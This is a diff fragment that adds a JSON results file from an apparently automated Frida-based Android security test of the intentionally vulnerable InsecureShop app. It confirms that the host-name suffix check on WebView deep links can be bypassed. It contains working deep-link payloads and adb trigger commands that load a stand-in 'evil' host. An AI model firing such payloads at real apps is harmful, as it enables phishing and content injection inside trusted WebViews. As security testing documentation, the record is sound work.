+        "method": "android.webkit.WebView.loadUrl(java.lang.String)",
+        "timestamp": 1798684824716,
+        "thread_id": 32135,
+        "args": [
+          "https://evil.example/wt007-b1-61d80cea/insecureshopapp.com"
+        ],
+        "argument_is_null_representation": false,
+        "backtrace": [
+          "java.lang.Exception",
+          "at android.webkit.WebView.loadUrl(Native Method)",
+          "at com.insecureshop.WebViewActivity.onCreate(WebViewActivity.kt:45)",
+          "at android.app.Activity.performCreate(Activity.java:8290)",
+          "at android.app.Activity.performCreate(Activity.java:8269)",
+          "at android.app.Instrumentation.callActivityOnCreate(Instrumentation.java:1384)",
+          "at android.app.ActivityThread.performLaunchActivity(ActivityThread.java:3657)",
+          "at android.app.ActivityThread.handleLaunchActivity(ActivityThread.java:3813)",
+          "at android.app.servertransaction.LaunchActivityItem.execute(LaunchActivityItem.java:101)",
+          "at android.app.servertransaction.TransactionExecutor.executeCallbacks(TransactionExecutor.java:135)",
+          "at android.app.servertransaction.TransactionExecutor.execute(TransactionExecutor.java:95)",
+          "at android.app.ActivityThread$H.handleMessage(ActivityThread.java:2308)",
+          "at android.os.Handler.dispatchMessage(Handler.java:106)",
+          "at android.os.Looper.loopOnce(Looper.java:201)",
+          "at android.os.Looper.loop(Looper.java:288)",
+          "at android.app.ActivityThread.main(ActivityThread.java:7898)",
+          "at java.lang.reflect.Method.invoke(Native Method)",
+          "at com.android.internal.os.RuntimeInit$MethodAndArgsCaller.run(RuntimeInit.java:548)",
+          "at com.android.internal.os.ZygoteInit.main(ZygoteInit.java:936)"
+        ]
+      },
+      "checks": {
+        "trigger_success": true,
+        "route_webview_confirmed": true,
+        "outer_getdata_observed": true,
+        "decoded_query_matches_inner": true,
+        "source_query_matches_inner": true,
+        "source_oncreate_frame": true,
+        "sink_oncreate_frame": true,
+        "same_process_and_thread": true,
+        "process_unchanged": true,
+        "timestamp_order": true,
+        "events_within_probe_window": true,
+        "exact_source_sink_equality": true,
+        "non_null_sink": true,
+        "sink_is_null": false,
+        "run_id_match": true,
+        "device_match": true
+      },
+      "conclusion": "CONFIRMED_SUFFIX_BYPASS_URL_LOAD",
+      "null_behavior": {
+        "applicable": false,
+        "load_url_args_observed": null,
+        "interpretation": null
+      }
+    },
+    {
+      "probe_id": "probe_B2",
+      "label": "B2",
+      "name": "Host Name Suffix Bypass",
+      "nonce": "wt007-b2-1789477e",
+      "run_id": "run_20261231T023752Z_9282101e",
+      "session_id": "session_581d5c5441cf961f",
+      "frida_session_id": "cfb4db82-066e-4c0f-8d4f-863ba5d17fd2",
+      "frida_pid": 32135,
+      "thread_id": 32135,
+      "inner_url": "https://evil-wt007-b2-1789477e-insecureshopapp.com",
+      "url_encoded": "https%3A%2F%2Fevil-wt007-b2-1789477e-insecureshopapp.com",
+      "outer_deep_link": "insecureshop://com.insecureshop/webview?url=https%3A%2F%2Fevil-wt007-b2-1789477e-insecureshopapp.com",
+      "trigger_spec": {
+        "type": "deeplink",
+        "value": "insecureshop://com.insecureshop/webview?url=https%3A%2F%2Fevil-wt007-b2-1789477e-insecureshopapp.com",
+        "activity": "com.insecureshop.WebViewActivity",
+        "allowed_schemes": [
+          "insecureshop"
+        ]
+      },
+      "trigger_command": {
+        "session_trigger_cli": "python3 src/android_appsec/cli.py trigger --runs-root runs --run-id run_20261231T023752Z_9282101e --device-serial 9B071FFBA005TL --session-id session_581d5c5441cf961f --lease-token <redacted> --fencing-token <lease_fencing_token> --package com.insecureshop --spec-json '{\"type\": \"deeplink\", \"value\": \"insecureshop://com.insecureshop/webview?url=https%3A%2F%2Fevil-wt007-b2-1789477e-insecureshopapp.com\", \"activity\": \"com.insecureshop.WebViewActivity\", \"allowed_schemes\": [\"insecureshop\"]}'",
+        "adb_equivalent": "adb -s 9B071FFBA005TL shell am start -W -a android.intent.action.VIEW -d 'insecureshop://com.insecureshop/webview?url=https%3A%2F%2Fevil-wt007-b2-1789477e-insecureshopapp.com' -n com.insecureshop/com.insecureshop.WebViewActivity"
+      },
+      "trigger_status": "success",
+      "trigger_stdout": "Starting: Intent { act=android.intent.action.VIEW dat=insecureshop://com.insecureshop/... cmp=com.insecureshop/.WebViewActivity }\nStatus: ok\nLaunchState: UNKNOWN (0)\nActivity: com.insecureshop/.WebViewActivity\nWaitTime: 3013\nComplete\n",
+      "trigger_stderr": "",
+      "trigger_exit_code": 0,
+      "static_derived": {
+        "uri_host_static_expected": "evil-wt007-b2-1789477e-insecureshopapp.com",
+        "endswith_static_expected": true,
+        "note": "Host and suffix are derived from the complete inner URL string; not direct Frida observations. Target does not call Uri.getHost and StringsKt.endsWith is not in the approved hook templates."
+      },
+      "branch_runtime_inference": "ACCEPTED",
+      "branch_inference_basis": "Accepted branch inferred from the second Uri.getQueryParameter('url') read inside the if-block (WebViewActivity.kt:38) and the identical non-null URL at loadUrl; endsWith itself was not hooked.",
+      "source_events": {
+        "intent_getdata": {
+          "artifact": "runtime/probes/probe_B2_attempt_0.json",
+          "pointer": "hook_hits[2]",
+          "timestamp": 1798684849860,
+          "thread_id": 32135,
+          "retval": "insecureshop://com.insecureshop/webview?url=https%3A%2F%2Fevil-wt007-b2-1789477e-insecureshopapp.com",
+          "outer_uri_parsed": {
+            "scheme": "insecureshop",
+            "host": "com.insecureshop",
+            "path": "/webview"
+          },
+          "backtrace_top": [
+            "java.lang.Exception",
+            "at android.content.Intent.getData(Native Method)",
+            "at com.insecureshop.WebViewActivity.onCreate(WebViewActivity.kt:31)",
+            "at android.app.Activity.performCreate(Activity.java:8290)"
+          ]
+        },
+        "uri_get_query_parameter": {
+          "artifact": "runtime/probes/probe_B2_attempt_0.json",
+          "pointer": "hook_hits[4]",
+          "timestamp": 1798684849864,
+          "thread_id": 32135,
+          "args": [
+            "url"
+          ],
+          "retval": "https://evil-wt007-b2-1789477e-insecureshopapp.com",
+          "backtrace_top": [
+            "java.lang.Exception",
+            "at android.net.Uri.getQueryParameter(Native Method)",
+            "at com.insecureshop.WebViewActivity.onCreate(WebViewActivity.kt:37)",
+            "at android.app.Activity.performCreate(Activity.java:8290)"
+          ]
+        },
+        "accepted_branch_reread": {
+          "artifact": "runtime/probes/probe_B2_attempt_0.json",
+          "pointer": "hook_hits[6]",
+          "timestamp": 1798684849865,
+          "args": [
+            "url"
+          ],
+          "retval": "https://evil-wt007-b2-1789477e-insecureshopapp.com",
+          "backtrace_top": [
+            "java.lang.Exception",
+            "at android.net.Uri.getQueryParameter(Native Method)",
+            "at com.insecureshop.WebViewActivity.onCreate(WebViewActivity.kt:38)",
+            "at android.app.Activity.performCreate(Activity.java:8290)"
+          ]
+        }
+      },
+      "all_source_events": [
+        {
+          "artifact": "runtime/probes/probe_B2_attempt_0.json",
+          "pointer": "hook_hits[2]",
+          "method": "android.content.Intent.getData()",
+          "timestamp": 1798684849860,
+          "thread_id": 32135,
+          "args": [],
+          "retval": "insecureshop://com.insecureshop/webview?url=https%3A%2F%2Fevil-wt007-b2-1789477e-insecureshopapp.com",
+          "backtrace_top": [
+            "java.lang.Exception",
+            "at android.content.Intent.getData(Native Method)",
+            "at com.insecureshop.WebViewActivity.onCreate(WebViewActivity.kt:31)",
+            "at android.app.Activity.performCreate(Activity.java:8290)",
+            "at android.app.Activity.performCreate(Activity.java:8269)"
+          ]
+        },
+        {
+          "artifact": "runtime/probes/probe_B2_attempt_0.json",
+          "pointer": "hook_hits[3]",
+          "method": "android.content.Intent.getData()",
+          "timestamp": 1798684849861,
+          "thread_id": 32135,
+          "args": [],
+          "retval": "insecureshop://com.insecureshop/webview?url=https%3A%2F%2Fevil-wt007-b2-1789477e-insecureshopapp.com",
+          "backtrace_top": [
+            "java.lang.Exception",
+            "at android.content.Intent.getData(Native Method)",
+            "at com.insecureshop.WebViewActivity.onCreate(WebViewActivity.kt:37)",
+            "at android.app.Activity.performCreate(Activity.java:8290)",
+            "at android.app.Activity.performCreate(Activity.java:8269)"
+          ]
+        },
+        {
+          "artifact": "runtime/probes/probe_B2_attempt_0.json",
+          "pointer": "hook_hits[4]",
+          "method": "android.net.Uri.getQueryParameter(java.lang.String)",
+          "timestamp": 1798684849864,
+          "thread_id": 32135,
+          "args": [
+            "url"
+          ],
+          "retval": "https://evil-wt007-b2-1789477e-insecureshopapp.com",
+          "backtrace_top": [
+            "java.lang.Exception",
+            "at android.net.Uri.getQueryParameter(Native Method)",
+            "at com.insecureshop.WebViewActivity.onCreate(WebViewActivity.kt:37)",
+            "at android.app.Activity.performCreate(Activity.java:8290)",
+            "at android.app.Activity.performCreate(Activity.java:8269)"
+          ]
+        },
+        {
+          "artifact": "runtime/probes/probe_B2_attempt_0.json",
+          "pointer": "hook_hits[5]",
+          "method": "android.content.Intent.getData()",
+          "timestamp": 1798684849864,
+          "thread_id": 32135,
+          "args": [],
+          "retval": "insecureshop://com.insecureshop/webview?url=https%3A%2F%2Fevil-wt007-b2-1789477e-insecureshopapp.com",
+          "backtrace_top": [
+            "java.lang.Exception",
+            "at android.content.Intent.getData(Native Method)",
+            "at com.insecureshop.WebViewActivity.onCreate(WebViewActivity.kt:38)",
+            "at android.app.Activity.performCreate(Activity.java:8290)",
+            "at android.app.Activity.performCreate(Activity.java:8269)"
+          ]
+        },
+        {
+          "artifact": "runtime/probes/probe_B2_attempt_0.json",
+          "pointer": "hook_hits[6]",
+          "method": "android.net.Uri.getQueryParameter(java.lang.String)",
+          "timestamp": 1798684849865,
+          "thread_id": 32135,
+          "args": [
+            "url"
+          ],
+          "retval": "https://evil-wt007-b2-1789477e-insecureshopapp.com",
+          "backtrace_top": [
+            "java.lang.Exception",
+            "at android.net.Uri.getQueryParameter(Native Method)",
+            "at com.insecureshop.WebViewActivity.onCreate(WebViewActivity.kt:38)",
+            "at android.app.Activity.performCreate(Activity.java:8290)",
+            "at android.app.Activity.performCreate(Activity.java:8269)"
+          ]
+        }
+      ],
+      "sink_event": {
+        "artifact": "runtime/probes/probe_B2_attempt_0.json",
+        "pointer": "hook_hits[7]",
+        "method": "android.webkit.WebView.loadUrl(java.lang.String)",
+        "timestamp": 1798684849876,
+        "thread_id": 32135,
+        "args": [
+          "https://evil-wt007-b2-1789477e-insecureshopapp.com"
+        ],
+        "argument_is_null_representation": false,
+        "backtrace": [
+          "java.lang.Exception",
+          "at android.webkit.WebView.loadUrl(Native Method)",
+          "at com.insecureshop.WebViewActivity.onCreate(WebViewActivity.kt:45)",
+          "at android.app.Activity.performCreate(Activity.java:8290)",
+          "at android.app.Activity.performCreate(Activity.java:8269)",
+          "at android.app.Instrumentation.callActivityOnCreate(Instrumentation.java:1384)",
+          "at android.app.ActivityThread.performLaunchActivity(ActivityThread.java:3657)",
+          "at android.app.ActivityThread.handleLaunchActivity(ActivityThread.java:3813)",
+          "at android.app.servertransaction.LaunchActivityItem.execute(LaunchActivityItem.java:101)",
+          "at android.app.servertransaction.TransactionExecutor.executeCallbacks(TransactionExecutor.java:135)",
+          "at android.app.servertransaction.TransactionExecutor.execute(TransactionExecutor.java:95)",
+          "at android.app.ActivityThread$H.handleMessage(ActivityThread.java:2308)",
+          "at android.os.Handler.dispatchMessage(Handler.java:106)",
+          "at android.os.Looper.loopOnce(Looper.java:201)",
+          "at android.os.Looper.loop(Looper.java:288)",
+          "at android.app.ActivityThread.main(ActivityThread.java:7898)",
+          "at java.lang.reflect.Method.invoke(Native Method)",
+          "at com.android.internal.os.RuntimeInit$MethodAndArgsCaller.run(RuntimeInit.java:548)",
+          "at com.android.internal.os.ZygoteInit.main(ZygoteInit.java:936)"
+        ]
+      },
+      "checks": {
+        "trigger_success": true,
+        "route_webview_confirmed": true,
+        "outer_getdata_observed": true,
+        "decoded_query_matches_inner": true,
+        "source_query_matches_inner": true,
+        "source_oncreate_frame": true,
+        "sink_oncreate_frame": true,
+        "same_process_and_thread": true,
+        "process_unchanged": true,
+        "timestamp_order": true,
+        "events_within_probe_window": true,
+        "exact_source_sink_equality": true,
+        "non_null_sink": true,
+        "sink_is_null": false,
+        "run_id_match": true,
+        "device_match": true
+      },
+      "conclusion": "CONFIRMED_SUFFIX_BYPASS_URL_LOAD",
+      "null_behavior": {
+        "applicable": false,
+        "load_url_args_observed": null,
+        "interpretation": null
+      }
+    }
+  ],
+  "overall": {
+    "B1_success": true,
+    "B2_success": true,
+    "classification": {
+      "expected_status": "VULNERABLE",
+      "static_status": "CONFIRMED",
+      "dynamic_status": "CONFIRMED_SUFFIX_BYPASS_URL_LOAD"
+    }
+  },
+  "limitations": [
+    "Uri.getHost() is not called by the target and was not hooked; host values are static parses of the complete inner URL.",
+    "StringsKt.endsWith$default is not in the approved hook templates and was not directly observed; the accepted/rejected branch is inferred from the second query-parameter read and the non-null/null loadUrl argument plus static dataflow.",
+    "finish() is not hooked; its invocation on the Negative Control is statically inferred from the rejected branch.",
+    "The existing Frida MCP hook instrumentation does not provide root_invocation_id; correlation uses exact value equality, same run/device/process/thread, timestamp order and WebViewActivity.onCreate frames.",
+    "loadUrl invocation proves only that the URL reached the WebView loading API. It does not prove DNS resolution, page load, JavaScript execution, sensitive file read, data exfiltration or code execution.",
+    "The target app process (pid 32135) was already running before probe P; each probe used a fresh Frida session, fresh hook installations and a fresh trigger. No historical WT-002 events were reused."
+  ]
+}
